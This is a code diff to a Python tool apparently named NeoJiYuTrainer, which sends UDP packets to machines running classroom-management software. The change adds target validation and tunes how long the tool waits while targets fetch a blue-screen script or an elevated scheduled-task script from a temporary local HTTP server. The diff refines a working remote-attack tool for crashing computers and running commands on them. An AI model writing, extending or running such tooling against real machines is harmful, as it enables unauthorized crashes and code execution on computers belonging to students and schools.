@@ -3,6 +3,7 @@
 from NeoJiYuTrainer.Packets import BlueScreen as packets_blue_screen
 from NeoJiYuTrainer.Packets import Elevated as packets_elevated
 from NeoJiYuTrainer.Shared.Logs import Cli as cli_log
+from NeoJiYuTrainer.System.Net.Targets import get_ip
 from NeoJiYuTrainer.System.Net.Udp import send_tracked
 
 
@@ -110,12 +111,17 @@ def print_delivery(outcome):
 def run_send(arguments):
     """执行一个远程消息、命令或设备操作子命令。"""
     log = cli_log.LOG
+    # 先校验目标，避免命令/蓝屏在地址非法时已经启动临时 HTTP 服务，
+    # 失败后服务仍要等 300 秒才关闭。
+    if not getattr(arguments, "ip", None):
+        raise ValueError("请填写目标地址（-ip）")
+    target_hosts = get_ip(arguments.ip)
     send_list = create_send_packets(arguments)
     if send_list:
         log.info(
             "开始发送",
             "发送",
-            "目标：%s；端口：%d；报文：%d 个；循环：%d 次；间隔：%d 秒"
+            "目标：%s；端口：%d；报文：%d 个；循环：%d 次；间隔：%.3g 秒"
             % (
                 arguments.ip,
                 arguments.p,
@@ -139,13 +145,19 @@ def run_send(arguments):
         print_delivery(outcome)
         if getattr(arguments, "e", "") == "b":
             # 脚本挂在本机 HTTP 服务上，进程退出前要留时间给目标取回。
-            if packets_blue_screen.wait_for_blue_screen():
+            wait_seconds = max(15, min(90, len(target_hosts)))
+            if packets_blue_screen.wait_for_blue_screen(
+                timeout=wait_seconds, expected=len(target_hosts)
+            ):
                 print("目标已取回蓝屏脚本")
             else:
                 print("等待目标取回蓝屏脚本超时，请确认目标能访问本机的临时端口")
         if getattr(arguments, "c", ""):
             # 命令同样挂在临时服务上，退出前等目标取回脚本。
-            if packets_elevated.wait_for_elevated():
+            wait_seconds = max(15, min(300, len(target_hosts) * 2))
+            if packets_elevated.wait_for_elevated(
+                timeout=wait_seconds, expected=len(target_hosts)
+            ):
                 print("目标已取回计划任务脚本，执行输出在公共目录的 out.txt")
             else:
                 print("等待目标取回计划任务脚本超时，请确认目标能访问本机的临时端口")
